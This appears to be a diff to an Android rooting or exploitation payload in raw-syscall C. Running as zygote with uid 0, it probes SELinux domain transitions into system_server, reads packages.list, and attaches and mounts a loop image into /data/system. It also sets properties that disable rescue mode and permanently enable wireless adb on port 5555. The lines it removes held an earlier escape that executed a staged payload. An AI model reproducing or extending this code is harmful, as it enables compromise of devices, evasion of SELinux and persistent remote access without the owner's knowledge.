@@ -1038,6 +1038,183 @@ static void setcomm(const char *s)
 	(void)sc(167, 15, (ul)s, 0, 0, 0, 0);
 }
 
+/* ---- v3.25 Phase0 domain-power probe ---- */
+static int pbits, tb_;		/* fresh copy in each forked probe child */
+
+static int hfmt(char *b, long v)	/* lowercase hex, returns length */
+{
+	char t[8];
+	int k = 0, n = 0;
+	unsigned long u = (unsigned long)v;
+
+	if (u == 0)
+		t[k++] = '0';
+	while (u && k < 7) {
+		int d = (int)(u & 15);
+
+		t[k++] = (char)(d < 10 ? '0' + d : 'a' + (d - 10));
+		u >>= 4;
+	}
+	while (k)
+		b[n++] = t[--k];
+	return n;
+}
+
+/* record one probe result: r must be0 (works) or -errno */
+static void pt(const char *label, long r)
+{
+	vapp(label);
+	vapp("=");
+	vnum(r);
+	vapp(" ");
+	if (r == 0)
+		pbits |= (1 << tb_);
+	tb_++;
+}
+
+/*
+ * The battery, run in the CURRENT domain. Mounts only after a
+ * successful unshare (never touch init's namespace), all of them
+ * die with this process's private namespace. Every test appends
+ * "<label>=<0|-errno> " to vlog; pbits gets one bit per test.
+ */
+static void probe_battery(void)
+{
+	long uns, r, fd, rr;
+	char lb[80], mb[20];
+
+	/* regression */
+	uns = sc(97, 0x20000, 0, 0, 0, 0, 0);
+	pt("T1", uns);
+
+	/* T20: zygote READ an existing system_data_file (backup path:
+	 * guest content in /data/system would need this) */
+	fd = sc(56, AT_FDCWD, (ul)"/data/system/packages.list", 0, 0, 0, 0);
+	rr = fd;
+	if (fd >= 0) {
+		rr = sc(63, fd, (ul)lb, 1, 0, 0, 0);
+		(void)sc(57, fd, 0, 0, 0, 0, 0);
+		if (rr >= 0)
+			rr = 0;
+	}
+	pt("T20", rr);
+
+	/* T21: zygote open loop0 O_RDONLY (the mode mount() needs —
+	 * yesterday's O_RDWR test may have failed on write alone) */
+	fd = sc(56, AT_FDCWD, (ul)"/dev/block/loop0", 0, 0, 0, 0);
+	pt("T21", fd >= 0 ? 0 : fd);
+	if (fd >= 0)
+		(void)sc(57, fd, 0, 0, 0, 0, 0);
+
+	if (uns == 0) {
+		/* R3e': mount the PRE-ATTACHED loop0 (leg B attaches it)
+		 * onto /data/system/.guest, retrying until attached */
+		r = sc(34, AT_FDCWD, (ul)"/data/system/.guest", 0755, 0, 0, 0);
+		pt("R3d", r);
+		if (r == 0) {
+			long mnt = -6;
+			int tries;
+
+			for (tries = 0; tries < 16 && mnt != 0; tries++) {
+				mnt = sc(40, (ul)"/dev/block/loop0",
+					 (ul)"/data/system/.guest",
+					 (ul)"ext4", 1, 0, 0);
+				if (mnt != 0) {
+					long ts[2];
+
+					ts[0] = 0;
+					ts[1] = 500000000;
+					(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
+				}
+			}
+			pt("R3e", mnt);
+			if (mnt == 0) {
+				fd = sc(56, AT_FDCWD,
+					(ul)"/data/system/.guest/marker.txt",
+					0, 0, 0, 0);
+				pt("R3f", fd >= 0 ? 0 : fd);
+				if (fd >= 0) {
+					rr = sc(63, fd, (ul)mb, 15, 0, 0, 0);
+					(void)sc(57, fd, 0, 0, 0, 0, 0);
+					if (rr > 0) {
+						mb[rr] = 0;
+						vapp("R3fcontent=");
+						vapp(mb);
+						vapp(" ");
+					}
+					rr = sc(8, (ul)"/data/system/.guest/marker.txt",
+						(ul)"security.selinux", (ul)lb, 63, 0, 0);
+					if (rr > 0) {
+						lb[rr] = 0;
+						vapp("R3flabel=");
+						vapp(lb);
+						vapp(" ");
+					} else {
+						vapp("R3flabel=none ");
+					}
+				}
+				(void)sc(39, (ul)"/data/system/.guest", 0, 0, 0, 0, 0);
+			}
+			(void)sc(35, AT_FDCWD, (ul)"/data/system/.guest", 0x200, 0, 0, 0);
+		}
+	}
+}
+
+/* leg B: system_server domain — the loop ATTACH candidate (block_device
+ * access unknown for every domain we can reach; shell and zygote are
+ * both proven denied). Also implicitly tests system_server's read of
+ * shell_data (the image file). Report via /data/system/.pbs (own class)
+ * with comm "b<hex>" as the guaranteed fallback. */
+static void probe_b2(void)
+{
+	long lp, img, r;
+
+	lp = sc(56, AT_FDCWD, (ul)"/dev/block/loop0", 2, 0, 0, 0);
+	pt("B1", lp >= 0 ? 0 : lp);
+	img = sc(56, AT_FDCWD, (ul)"/data/local/tmp/t.img", 0, 0, 0, 0);
+	pt("B2", img >= 0 ? 0 : img);
+	if (lp >= 0 && img >= 0) {
+		r = sc(29, lp, 0x4C00, img, 0, 0, 0);	/* LOOP_SET_FD */
+		pt("B3", r);
+		/* on success LEAVE IT ATTACHED (leg A mounts it; closing
+		 * the fds does not detach) */
+	}
+	if (img >= 0)
+		(void)sc(57, img, 0, 0, 0, 0, 0);
+	if (lp >= 0)
+		(void)sc(57, lp, 0, 0, 0, 0, 0);
+}
+
+/* write the vlog report; on write failure keep the result reachable
+ * through comm (works in every domain) and sleep forever */
+static void probe_report(const char *path, char pfx)
+{
+	int fd = (int)sc(56, AT_FDCWD, (ul)path, O_WRT, 0644, 0, 0);
+
+	if (fd >= 0) {
+		(void)sc(52, fd, 0644, 0, 0, 0, 0);	/* umask would give0600 */
+		(void)sc(64, fd, (ul)vlog, (ul)vln, 0, 0, 0);
+		(void)sc(57, fd, 0, 0, 0, 0, 0);
+		sc(93, 0, 0, 0, 0, 0, 0);	/* report on disk: done */
+	}
+	{
+		char c[8];
+		int n = 0;
+
+		c[n++] = pfx;
+		n += hfmt(c + n, pbits);
+		c[n] = 0;
+		setcomm(c);
+	}
+	for (;;) {
+		long ts[2];
+
+		ts[0] = 1;
+		ts[1] = 0;
+		(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
+	}
+}
+
 /*
  * v3.20 LOOPS ENTRY: forks the three renamed root loops, then exits.
  * Reached from the -DLOOPS_ONLY build (staged at
@@ -1250,78 +1427,68 @@ void pw_main(unsigned long entry_sp)
 				guard_loop();	/* never returns */
 		}
 
-		/* v3.24 ESCAPE: the two UNTESTED zygote transitions,
-		 * comm-reported (read /proc/PID/comm, not ps NAME).
-		 * Proven dead and removed: PR_SET_MM_EXE_FILE (kernel
-		 * applies the exec-perm check in-domain -> EACCES),
-		 * setcon system_server_startup (works, but exec of
-		 * shell_data_file from there = EACCES and the domain hop
-		 * poisons later attempts), untrusted exec (EACCES), direct
-		 * zygote exec (EACCES), memfd exec (EACCES).
-		 * PRIMARY this cycle is the .z1i injection (zhook in the
-		 * zygote image); this escape is the free bonus attempt:
-		 *   B) setcon shell        -> exec pL
-		 *   C) setcon platform_app -> exec pL
-		 * Comm: e0, b0|bD<err>|bX<err>, c0|cD<err>|cX<err>.
-		 * Success = loops: comm "kloop", TCP39546/7, .L1-3. */
+		/* v3.28 MAKE-OR-BREAK PROBE:
+		 *  leg A (zygote): T20 read system_data, T21 open loop0
+		 *     O_RDONLY, R3e' mount the pre-attached loop -> guest tree
+		 *  leg B (system_server): B1 open loop0, B2 read image
+		 *     (shell_data!), B3 LOOP_SET_FD = THE attach
+		 * Reports: .probe_z (adb-readable), .pbs + comm "b<hex>". */
 		{
-			long c = sc(220, 17, 0, 0, 0, 0, 0);
+			long c;
 
+			(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.probe_z", 0, 0, 0, 0);
+			c = sc(220, 17, 0, 0, 0, 0, 0);
 			if (c == 0) {
-				char *a[2];
-				char eb[16];
-				long er, r;
-				int n, di;
-				const char *doms[2];
+				(void)sc(157, 0, 0, 0, 0, 0, 0);
+				probe_battery();
+				probe_report("/data/dalvik-cache/.probe_z", 'z');
+			}
+			c = sc(220, 17, 0, 0, 0, 0, 0);
+			if (c == 0) {
+				long r1;
 
-				(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
-				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.L1", 0, 0, 0, 0);
-				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.L2", 0, 0, 0, 0);
-				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.L3", 0, 0, 0, 0);
-				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.l32", 0, 0, 0, 0);
-				setcomm("e0");
-				mk("/data/dalvik-cache/.xe", "e0");
-				a[0] = (char *)"/data/local/tmp/stage/pL";
-				a[1] = 0;
+				(void)sc(157, 0, 0, 0, 0, 0, 0);
+				r1 = setcon_ctx("u:r:system_server_startup:s0");
+				pt("SC1", r1 >= 0 ? 0 : r1);
+				r1 = setcon_ctx("u:r:system_server:s0");
+				pt("SC2", r1 >= 0 ? 0 : r1);
+				probe_b2();
+				probe_report("/data/system/.pbs", 'b');
+			}
+		}
+		/* v3.29 SURVIVAL PROBES: we run as zygote/uid0 — the only
+		 * domain that might get `set` on these. disarm Huawei/AOSP
+		 * rescue (kills the ~13.5min stall budget) and arm wireless
+		 * adb for every future boot (kills the USB/PIN dance).
+		 * Host verifies with getprop during the stall; rc lives in
+		 * the property_service answer, not here. */
+		{
+			const char *props[2][3];
 
-				doms[0] = (const char *)"u:r:shell:s0";
-				doms[1] = (const char *)"u:r:platform_app:s0";
-				for (di = 0; di < 2; di++) {
-					eb[0] = (char)('b' + di);
-					eb[1] = '0';
-					eb[2] = 0;
-					setcomm(eb);
-					r = setcon_ctx(doms[di]);
-					if (r < 0) {
-						n = 0;
-						eb[n++] = (char)('b' + di);
-						eb[n++] = 'D';
-						n += ufmt(eb + n, -r);
-						eb[n] = 0;
-						mk("/data/dalvik-cache/.xe", eb);
-						setcomm(eb);
-						continue;
+			props[0][0] = "persist.sys.disable_rescue";
+			props[0][1] = "1";
+			props[0][2] = 0;
+			props[1][0] = "persist.adb.tcp.port";
+			props[1][1] = "5555";
+			props[1][2] = 0;
+			{
+				int pi;
+
+				for (pi = 0; pi < 2; pi++) {
+					long c = sc(220, 17, 0, 0, 0, 0, 0);
+
+					if (c == 0) {
+						char *a[4];
+
+						(void)sc(157, 0, 0, 0, 0, 0, 0);
+						a[0] = (char *)"setprop";
+						a[1] = (char *)props[pi][0];
+						a[2] = (char *)props[pi][1];
+						a[3] = 0;
+						sc(221, (ul)"/system/bin/setprop",
+						   (ul)a, envp_ul, 0, 0, 0);
+						sc(93, 127, 0, 0, 0, 0, 0);
 					}
-					er = sc(221,
-						(ul)"/data/local/tmp/stage/pL",
-						(ul)a, envp_ul, 0, 0, 0);
-					if (er >= 0)
-						sc(93, 0, 0, 0, 0, 0, 0);
-					n = 0;
-					eb[n++] = (char)('b' + di);
-					eb[n++] = 'X';
-					n += ufmt(eb + n, -er);
-					eb[n] = 0;
-					mk("/data/dalvik-cache/.xe", eb);
-					setcomm(eb);
-				}
-				kline("v3.24: escape failed\n");
-				for (;;) {
-					long ts[2];
-
-					ts[0] = 1;
-					ts[1] = 0;
-					(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
 				}
 			}
 		}
